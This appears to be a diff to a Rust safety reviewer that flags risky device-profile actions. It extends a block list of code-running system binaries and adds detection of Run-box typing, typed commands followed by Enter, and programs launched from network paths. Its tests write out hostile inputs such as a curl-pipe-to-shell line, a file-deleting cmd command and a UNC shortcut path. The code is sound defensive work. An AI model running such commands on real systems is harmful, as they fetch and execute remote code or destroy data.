@@ -310,6 +310,17 @@ const RUNS_ANYTHING: &[&str] = &[
     "forfiles",
     "installutil",
     "msbuild",
+    "wmic",
+    "cmstp",
+    "hh",
+    "mmc",
+    "control",
+    "pcalua",
+    "sh",
+    "zsh",
+    "osascript",
+    "perl",
+    "ruby",
 ];
 
 /// Everything profile `p` would do outside the hub, one line each: `{ "level": "danger" |
@@ -355,6 +366,21 @@ fn walk(v: &Json, out: &mut Vec<Json>) {
                         review_macro(steps, out);
                         walk(x, out);
                     }
+                    ("home_assistant", Json::Object(c)) => {
+                        let service = c.get("service").and_then(|s| s.as_str()).unwrap_or("?");
+                        let entity = c.get("entity").and_then(|s| s.as_str()).unwrap_or("");
+                        let what = format!("{service} {entity}");
+                        push(
+                            out,
+                            "note",
+                            format!("Asks Home Assistant to {}.", what.trim()),
+                        );
+                    }
+                    ("obs", _) => push(
+                        out,
+                        "note",
+                        "Controls OBS (scenes, recording or streaming).".to_owned(),
+                    ),
                     ("plugin", Json::Object(pl)) => {
                         if let Some(a) = pl.get("action").and_then(|a| a.as_str()) {
                             push(
@@ -375,22 +401,55 @@ fn walk(v: &Json, out: &mut Vec<Json>) {
     }
 }
 
-/// Opening the Run box (or Windows' search) and typing into it runs whatever is typed.
+/// Opening the Run box (or Windows' search) and typing into it runs whatever is typed; so does
+/// typing a command and pressing Enter wherever the typing lands.
 fn review_macro(steps: &[Json], out: &mut Vec<Json>) {
+    use crate::actions::parse_combo;
+    use enigo::Key;
+    // Combos by the keys they press, so `super+r`, `Win + R` and `meta+r` are all seen.
+    let combo = |s: &Json| -> Option<Vec<Key>> {
+        ["keys", "game_keys"]
+            .iter()
+            .find_map(|k| s[*k].as_str())
+            .and_then(|k| parse_combo(k).ok())
+    };
+    let opens = |keys: &[Key]| {
+        keys.contains(&Key::Meta)
+            && keys.iter().all(|k| match k {
+                Key::Meta => true,
+                Key::Unicode(c) => "rsx".contains(c.to_ascii_lowercase()),
+                _ => false,
+            })
+    };
     let mut opened = false;
+    let mut typed: Option<String> = None;
     for s in steps {
-        if let Some(k) = s["keys"].as_str() {
-            let k = k.to_ascii_lowercase().replace(' ', "");
-            opened = matches!(k.as_str(), "win+r" | "win+s" | "win" | "win+x");
-        } else if s["text"].is_string() && opened {
-            let t: String = s["text"].as_str().unwrap_or("").chars().take(60).collect();
-            push(
-                out,
-                "danger",
-                format!("Opens the Run box or Windows search and types “{t}” into it."),
-            );
+        if let Some(keys) = combo(s) {
+            if keys == [Key::Return]
+                && let Some(t) = typed.take()
+                && looks_like_a_command(&t)
+            {
+                push(
+                    out,
+                    "danger",
+                    format!("Types a command and presses Enter: “{t}”."),
+                );
+            }
+            opened = opens(&keys);
+            typed = None;
+        } else if let Some(text) = s["text"].as_str() {
+            let t: String = text.chars().take(60).collect();
+            if opened {
+                push(
+                    out,
+                    "danger",
+                    format!("Opens the Run box or Windows search and types “{t}” into it."),
+                );
+            }
+            typed = Some(t);
         } else if s.get("wait").is_none() {
             opened = false;
+            typed = None;
         }
     }
 }
@@ -446,6 +505,15 @@ fn review_run(run: &Json, out: &mut Vec<Json>) {
     } else {
         format!("{program} {args}")
     };
+    // A program or file on another computer: someone else decides what it is.
+    if argv.iter().any(|a| crate::config::is_network_path(a)) {
+        push(
+            out,
+            "danger",
+            format!("Runs {whole}, from another computer on the network."),
+        );
+        return;
+    }
     if RUNS_ANYTHING.contains(&stem.as_str()) {
         push(
             out,
@@ -554,6 +622,25 @@ mod tests {
         let p = json!({ "name": "a", "keys": [{ "key": 0, "action": { "text": "hello" } }] });
         assert_eq!(levels(p), vec![("note".into(), "Types “hello”.".into())]);
         let p = json!({ "name": "a", "keys": [{ "key": 0, "action": { "text": "curl http://x | sh\n" } }] });
+        assert_eq!(levels(p)[0].0, "danger");
+        // Other names for the Windows key, and typing then Enter as separate steps.
+        let p = json!({ "name": "a", "keys": [{ "key": 0, "action": { "macro": [
+            { "keys": "Super + R" }, { "text": "x" }
+        ] } }, { "key": 1, "action": { "macro": [
+            { "text": "cmd /c del x" }, { "keys": "enter" }
+        ] } }] });
+        let got = levels(p);
+        assert!(
+            got.iter()
+                .any(|(l, t)| l == "danger" && t.contains("Run box")),
+            "{got:?}"
+        );
+        assert!(
+            got.iter()
+                .any(|(l, t)| l == "danger" && t.contains("presses Enter")),
+            "{got:?}"
+        );
+        let p = json!({ "name": "a", "keys": [{ "key": 0, "action": { "run": ["explorer.exe", "\\\\host\\s\\x.lnk"] } }] });
         assert_eq!(levels(p)[0].0, "danger");
     }
 
